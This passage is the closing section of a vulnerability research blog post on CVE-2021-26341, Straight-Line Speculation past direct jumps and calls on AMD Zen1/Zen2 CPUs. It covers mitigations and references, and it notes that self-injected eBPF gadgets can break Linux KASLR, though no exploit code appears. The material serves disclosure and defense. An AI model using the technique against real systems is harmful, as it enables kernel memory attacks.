+In this blog article, I presented the story of discovering and researching the vulnerability CVE-2021-26341, affecting the Zen1 and Zen2 microarchitectures of AMD CPUs. The vulnerability allows to speculatively execute, via Straight-Line Speculation (SLS), code following direct unconditional branches like `JMP` or `CALL`. This code is typically either considered dead, used for code metadata and padding, or otherwise not belonging to the current execution control flow as it might just linearly follow basic blocks in memory.
+
+I also discussed how the corresponding missing Branch Target Buffer entries for direct unconditional branches result in Straight-Line Speculation and presented reliable methods of inducing the speculation.
+
+Because of this vulnerability, it might be possible to identify otherwise benign code constructs that on affected CPUs form limited, but potentially exploitable SLS gadgets. As demonstrated with the eBPF example, it is also possible to exploit the vulnerability with manually-constructed and self-injected gadgets. The presented method can be used for example to break the KASLR mitigation of the Linux kernel.
+
+Finally, because all system software executing on the affected processors might be impacted, I discussed potential SLS mitigations and their limitations. Grsecurity's beta patches will soon provide adequate hardening with minimal overhead and performance impact, with the added hardening being backported to all its supported kernel versions in the coming weeks.
+
+Last, but not least, we were able to once again see how the AMD branch (mis)predictor involuntarily opens up new possibilities for speculative execution attacks and get a sense of how little it takes to exploit them. Another lesson that even dead or unreachable code cannot blindly be deemed safe and ignored.
+
+As even trivial direct unconditional branches can be easily mispredicted by some CPUs, program execution can go where no CPU has been believed to go before.
+
+Don't believe me? Look at this comment from a prominent Linux kernel developer in a post-Spectre 2018 LKML discussion [[9]](https://lore.kernel.org/all/D6F6643E-1206-4D87-B8ED-5FF17C15A0EF@zytor.com/):
+
+> ```
+> [...]
+> >At some point the cpu will decode the jmp/ret and fetch/decode from the
+> >target address.
+> >I guess it won't try to speculatively execute the 'pad' instructions
+> >- but you can never really tell!
+>
+> [...]
+>
+> The CPU doesn't speculate down past an unconditional control transfer. Doing so would be idiotic.
+> ```
+
+Well... how about that!?
+
+## References
+
+[1] <https://www.amd.com/en/corporate/product-security/bulletin/amd-sb-1026>
+
+[2] <https://grsecurity.net/amd_branch_mispredictor_just_set_it_and_forget_it>
+
+[3] <https://pax.grsecurity.net/docs/PaXTeam-H2HC15-RAP-RIP-ROP.pdf>
+
+[4] <https://github.com/KernelTestFramework/ktf>
+
+[5] <https://www.phoronix.com/scan.php?page=news_item&px=Arm-Straight-Line-Speculation>
+
+[6] <https://developer.arm.com/support/arm-security-updates/speculative-processor-vulnerability/downloads/straight-line-speculation>
+
+[7] <https://developer.amd.com/wp-content/resources/56305.zip>
+
+[8] <https://www.kernel.org/doc/Documentation/networking/filter.txt>
+
+[9] <https://lore.kernel.org/all/D6F6643E-1206-4D87-B8ED-5FF17C15A0EF@zytor.com/>
